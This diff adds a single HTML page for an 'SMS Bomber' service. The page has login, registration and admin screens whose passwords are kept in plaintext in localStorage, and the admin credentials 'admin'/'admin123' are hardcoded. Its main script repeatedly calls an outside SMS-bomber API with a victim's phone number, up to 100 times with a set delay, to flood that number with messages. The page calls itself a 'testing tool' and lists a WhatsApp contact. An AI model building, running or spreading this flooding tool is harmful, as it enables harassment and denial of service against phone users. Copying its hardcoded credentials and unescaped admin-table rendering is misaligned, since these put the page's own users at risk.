@@ -1,0 +1,499 @@
+<!DOCTYPE html>
+<html lang="en">
+<head>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>SMS Bomber - عالمگیر پاور بوائے</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: 'Arial', sans-serif;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            min-height: 100vh;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            padding: 20px;
+        }
+
+        .container {
+            background: rgba(255, 255, 255, 0.95);
+            backdrop-filter: blur(10px);
+            border-radius: 20px;
+            padding: 40px;
+            box-shadow: 0 20px 40px rgba(0, 0, 0, 0.1);
+            width: 100%;
+            max-width: 450px;
+            text-align: center;
+            transition: transform 0.3s ease;
+            display: none; /* Hidden by default, shown via JS */
+        }
+
+        .container.active {
+            display: block;
+        }
+
+        .logo {
+            font-size: 2.5em;
+            font-weight: bold;
+            color: #667eea;
+            margin-bottom: 10px;
+            text-shadow: 2px 2px 4px rgba(0, 0, 0, 0.1);
+        }
+
+        .subtitle {
+            color: #666;
+            margin-bottom: 30px;
+            font-size: 1.1em;
+        }
+
+        .form-group {
+            margin-bottom: 20px;
+            text-align: left;
+        }
+
+        .form-group label {
+            display: block;
+            margin-bottom: 8px;
+            color: #333;
+            font-weight: 600;
+            font-size: 0.95em;
+            text-transform: uppercase;
+            letter-spacing: 0.5px;
+        }
+
+        .form-group input {
+            width: 100%;
+            padding: 12px;
+            border: 2px solid #e1e5e9;
+            border-radius: 10px;
+            font-size: 16px;
+            transition: all 0.3s ease;
+            background: #f8f9fa;
+        }
+
+        .form-group input:focus {
+            outline: none;
+            border-color: #667eea;
+            background: white;
+            box-shadow: 0 0 0 3px rgba(102, 126, 234, 0.1);
+        }
+
+        .btn {
+            width: 100%;
+            padding: 15px;
+            background: linear-gradient(135deg, #667eea 0%, #764ba2 100%);
+            color: white;
+            border: none;
+            border-radius: 12px;
+            font-size: 18px;
+            font-weight: bold;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            text-transform: uppercase;
+            letter-spacing: 1px;
+            margin-top: 10px;
+        }
+
+        .btn:hover {
+            transform: translateY(-2px);
+            box-shadow: 0 10px 25px rgba(102, 126, 234, 0.3);
+        }
+
+        .btn-danger {
+            background: linear-gradient(135deg, #ff416c 0%, #ff4b2b 100%);
+        }
+
+        .status {
+            margin-top: 20px;
+            padding: 15px;
+            border-radius: 10px;
+            font-weight: 600;
+            display: none;
+        }
+
+        .status.success { background: #d4edda; color: #155724; border: 1px solid #c3e6cb; }
+        .status.error { background: #f8d7da; color: #721c24; border: 1px solid #f5c6cb; }
+        .status.info { background: #d1ecf1; color: #0c5460; border: 1px solid #bee5eb; }
+
+        .footer {
+            margin-top: 30px;
+            padding-top: 20px;
+            border-top: 1px solid #e1e5e9;
+        }
+
+        .powered-by {
+            color: #666;
+            font-size: 0.9em;
+            margin-bottom: 10px;
+        }
+
+        .whatsapp-link {
+            display: inline-block;
+            background: #25d366;
+            color: white;
+            padding: 10px 20px;
+            border-radius: 25px;
+            text-decoration: none;
+            font-weight: 600;
+            transition: all 0.3s ease;
+        }
+
+        .progress-bar {
+            width: 100%;
+            height: 6px;
+            background: #e1e5e9;
+            border-radius: 3px;
+            margin-top: 15px;
+            overflow: hidden;
+            display: none;
+        }
+
+        .progress-fill {
+            height: 100%;
+            background: linear-gradient(90deg, #667eea, #764ba2);
+            width: 0%;
+            transition: width 0.3s ease;
+        }
+
+        .switch-link {
+            margin-top: 15px;
+            display: block;
+            color: #667eea;
+            text-decoration: none;
+            font-size: 0.9em;
+            cursor: pointer;
+        }
+
+        /* Admin Table Styles */
+        .admin-table {
+            width: 100%;
+            border-collapse: collapse;
+            margin-top: 20px;
+            font-size: 0.8em;
+        }
+        .admin-table th, .admin-table td {
+            border: 1px solid #ddd;
+            padding: 8px;
+            text-align: left;
+        }
+        .admin-table th {
+            background-color: #667eea;
+            color: white;
+        }
+        .delete-btn {
+            background: #ff4b2b;
+            color: white;
+            border: none;
+            padding: 5px 10px;
+            border-radius: 5px;
+            cursor: pointer;
+        }
+
+        @media (max-width: 480px) {
+            .container { padding: 30px 20px; margin: 10px; }
+            .logo { font-size: 2em; }
+        }
+    </style>
+</head>
+<body>
+
+    <!-- Login Container -->
+    <div id="loginContainer" class="container active">
+        <div class="logo">LOGIN</div>
+        <div class="subtitle">Welcome back to عالمگیر پاور بوائے</div>
+        <form id="loginForm">
+            <div class="form-group">
+                <label>Username or Email</label>
+                <input type="text" id="loginId" placeholder="Enter username or email" required>
+            </div>
+            <div class="form-group">
+                <label>Password</label>
+                <input type="password" id="loginPassword" placeholder="Enter password" required>
+            </div>
+            <button type="submit" class="btn">Login</button>
+            <a class="switch-link" onclick="showSection('registerContainer')">Don't have an account? Register</a>
+            <a class="switch-link" onclick="showSection('adminLoginContainer')">Admin Login</a>
+        </form>
+        <div id="loginStatus" class="status"></div>
+    </div>
+
+    <!-- Register Container -->
+    <div id="registerContainer" class="container">
+        <div class="logo">REGISTER</div>
+        <div class="subtitle">Create your account</div>
+        <form id="registerForm">
+            <div class="form-group">
+                <label>Username</label>
+                <input type="text" id="regUsername" placeholder="Choose username" required>
+            </div>
+            <div class="form-group">
+                <label>Email</label>
+                <input type="email" id="regEmail" placeholder="Enter email" required>
+            </div>
+            <div class="form-group">
+                <label>Password</label>
+                <input type="password" id="regPassword" placeholder="Create password" required>
+            </div>
+            <div class="form-group">
+                <label>Confirm Password</label>
+                <input type="password" id="regConfirmPassword" placeholder="Confirm password" required>
+            </div>
+            <button type="submit" class="btn">Register</button>
+            <a class="switch-link" onclick="showSection('loginContainer')">Already have an account? Login</a>
+        </form>
+        <div id="regStatus" class="status"></div>
+    </div>
+
+    <!-- Admin Login Container -->
+    <div id="adminLoginContainer" class="container">
+        <div class="logo">ADMIN</div>
+        <div class="subtitle">Admin Access Only</div>
+        <form id="adminLoginForm">
+            <div class="form-group">
+                <label>Admin Username</label>
+                <input type="text" id="adminUser" placeholder="Admin username" required>
+            </div>
+            <div class="form-group">
+                <label>Admin Password</label>
+                <input type="password" id="adminPass" placeholder="Admin password" required>
+            </div>
+            <button type="submit" class="btn">Admin Login</button>
+            <a class="switch-link" onclick="showSection('loginContainer')">Back to User Login</a>
+        </form>
+        <div id="adminLoginStatus" class="status"></div>
+    </div>
+
+    <!-- Main Bomber Container -->
+    <div id="bomberContainer" class="container">
+        <div class="logo">SMS BOMBER</div>
+        <div class="subtitle">Advanced SMS Testing Tool by عالمگیر پاور بوائے</div>
+        
+        <form id="bomberForm">
+            <div class="form-group">
+                <label for="phoneNumber">ENTER YOUR NUMBER</label>
+                <input type="tel" id="phoneNumber" placeholder="923001234567" required>
+            </div>
+            <div class="form-group">
+                <label for="registerAmount">ENTER AMOUNT OF REGISTER</label>
+                <input type="number" id="registerAmount" placeholder="10" min="1" max="100" required>
+            </div>
+            <div class="form-group">
+                <label for="delaySeconds">ENTER SEC OF DELAYS</label>
+                <input type="number" id="delaySeconds" placeholder="5" min="1" max="60" required>
+            </div>
+            <button type="submit" class="btn" id="startButton">START NOW</button>
+            <div class="progress-bar" id="progressBar"><div class="progress-fill" id="progressFill"></div></div>
+            <div class="status" id="statusMessage"></div>
+        </form>
+        
+        <button class="btn btn-danger" style="margin-top: 20px;" onclick="logout()">LOGOUT</button>
+
+        <div class="footer">
+            <div class="powered-by">POWERED BY عالمگیر پاور بوائے</div>
+            <div class="powered-by">Helpline: 03450730557</div>
+            <a href="https://wa.me/923450730557" class="whatsapp-link" target="_blank">📱 Contact on WhatsApp</a>
+        </div>
+    </div>
+
+    <!-- Admin Panel Container -->
+    <div id="adminPanelContainer" class="container" style="max-width: 600px;">
+        <div class="logo">ADMIN PANEL</div>
+        <div class="subtitle">Manage Users</div>
+        
+        <div style="overflow-x: auto;">
+            <table class="admin-table">
+                <thead>
+                    <tr>
+                        <th>Username</th>
+                        <th>Email</th>
+                        <th>Action</th>
+                    </tr>
+                </thead>
+                <tbody id="userTableBody">
+                    <!-- Users will be listed here -->
+                </tbody>
+            </table>
+        </div>
+
+        <button class="btn btn-danger" style="margin-top: 20px;" onclick="logout()">LOGOUT ADMIN</button>
+    </div>
+
+    <script>
+        // --- Database Simulation (LocalStorage) ---
+        const DB_KEY = 'bomber_users_db';
+        const ADMIN_USER = 'admin';
+        const ADMIN_PASS = 'admin123';
+
+        function getUsers() {
+            const data = localStorage.getItem(DB_KEY);
+            return data ? JSON.parse(data) : [];
+        }
+
+        function saveUsers(users) {
+            localStorage.setItem(DB_KEY, JSON.stringify(users));
+        }
+
+        // --- Navigation ---
+        function showSection(id) {
+            document.querySelectorAll('.container').forEach(c => c.classList.remove('active'));
+            document.getElementById(id).classList.add('active');
+        }
+
+        function logout() {
+            showSection('loginContainer');
+        }
+
+        // --- Registration ---
+        document.getElementById('registerForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const user = document.getElementById('regUsername').value.trim();
+            const email = document.getElementById('regEmail').value.trim();
+            const pass = document.getElementById('regPassword').value;
+            const confirm = document.getElementById('regConfirmPassword').value;
+            const status = document.getElementById('regStatus');
+
+            if (pass !== confirm) {
+                status.textContent = "Passwords do not match!";
+                status.className = "status error";
+                status.style.display = "block";
+                return;
+            }
+
+            let users = getUsers();
+            if (users.find(u => u.username === user || u.email === email)) {
+                status.textContent = "Username or Email already exists!";
+                status.className = "status error";
+                status.style.display = "block";
+                return;
+            }
+
+            users.push({ username: user, email: email, password: pass });
+            saveUsers(users);
+            status.textContent = "Registration Successful! Please Login.";
+            status.className = "status success";
+            status.style.display = "block";
+            setTimeout(() => showSection('loginContainer'), 2000);
+        });
+
+        // --- User Login ---
+        document.getElementById('loginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const id = document.getElementById('loginId').value.trim();
+            const pass = document.getElementById('loginPassword').value;
+            const status = document.getElementById('loginStatus');
+
+            let users = getUsers();
+            const user = users.find(u => (u.username === id || u.email === id) && u.password === pass);
+
+            if (user) {
+                showSection('bomberContainer');
+            } else {
+                status.textContent = "Invalid credentials!";
+                status.className = "status error";
+                status.style.display = "block";
+            }
+        });
+
+        // --- Admin Login ---
+        document.getElementById('adminLoginForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const user = document.getElementById('adminUser').value.trim();
+            const pass = document.getElementById('adminPass').value;
+            const status = document.getElementById('adminLoginStatus');
+
+            if (user === ADMIN_USER && pass === ADMIN_PASS) {
+                loadAdminPanel();
+                showSection('adminPanelContainer');
+            } else {
+                status.textContent = "Invalid Admin credentials!";
+                status.className = "status error";
+                status.style.display = "block";
+            }
+        });
+
+        // --- Admin Panel Logic ---
+        function loadAdminPanel() {
+            const users = getUsers();
+            const tbody = document.getElementById('userTableBody');
+            tbody.innerHTML = '';
+            users.forEach((u, index) => {
+                const row = `<tr>
+                    <td>${u.username}</td>
+                    <td>${u.email}</td>
+                    <td><button class="delete-btn" onclick="deleteUser(${index})">Delete</button></td>
+                </tr>`;
+                tbody.innerHTML += row;
+            });
+        }
+
+        function deleteUser(index) {
+            if (confirm("Are you sure you want to delete this user?")) {
+                let users = getUsers();
+                users.splice(index, 1);
+                saveUsers(users);
+                loadAdminPanel();
+            }
+        }
+
+        // --- Bomber Logic (Original) ---
+        const bomberForm = document.getElementById('bomberForm');
+        const startButton = document.getElementById('startButton');
+        const statusMessage = document.getElementById('statusMessage');
+        const progressBar = document.getElementById('progressBar');
+        const progressFill = document.getElementById('progressFill');
+
+        function showStatus(message, type) {
+            statusMessage.textContent = message;
+            statusMessage.className = `status ${type}`;
+            statusMessage.style.display = 'block';
+        }
+
+        async function callAPI(phoneNumber) {
+            const apiUrl = `https://shadowscriptz.xyz/shadowapisv4/smsbomberapi.php?number=${phoneNumber}`;
+            try {
+                await fetch(apiUrl, { method: 'GET', mode: 'no-cors' });
+                return { success: true };
+            } catch (error) {
+                return { success: false, error: error.message };
+            }
+        }
+
+        bomberForm.addEventListener('submit', async function(e) {
+            e.preventDefault();
+            const phoneNumber = document.getElementById('phoneNumber').value.trim();
+            const registerAmount = parseInt(document.getElementById('registerAmount').value);
+            const delaySeconds = parseInt(document.getElementById('delaySeconds').value);
+            
+            startButton.disabled = true;
+            startButton.textContent = 'PROCESSING...';
+            statusMessage.style.display = 'none';
+            progressBar.style.display = 'block';
+            
+            try {
+                for (let i = 0; i < registerAmount; i++) {
+                    const progress = ((i + 1) / registerAmount) * 100;
+                    progressFill.style.width = progress + '%';
+                    showStatus(`Sending SMS ${i + 1} of ${registerAmount}...`, 'info');
+                    await callAPI(phoneNumber);
+                    if (i < registerAmount - 1) {
+                        await new Promise(resolve => setTimeout(resolve, delaySeconds * 1000));
+                    }
+                }
+                showStatus(`Successfully completed! Sent ${registerAmount} SMS to ${phoneNumber}`, 'success');
+            } catch (error) {
+                showStatus(`Error: ${error.message}`, 'error');
+            } finally {
+                startButton.disabled = false;
+                startButton.textContent = 'START NOW';
+                setTimeout(() => { progressBar.style.display = 'none'; progressFill.style.width = '0%'; }, 3000);
+            }
+        });
+    </script>
+</body>
+</html>
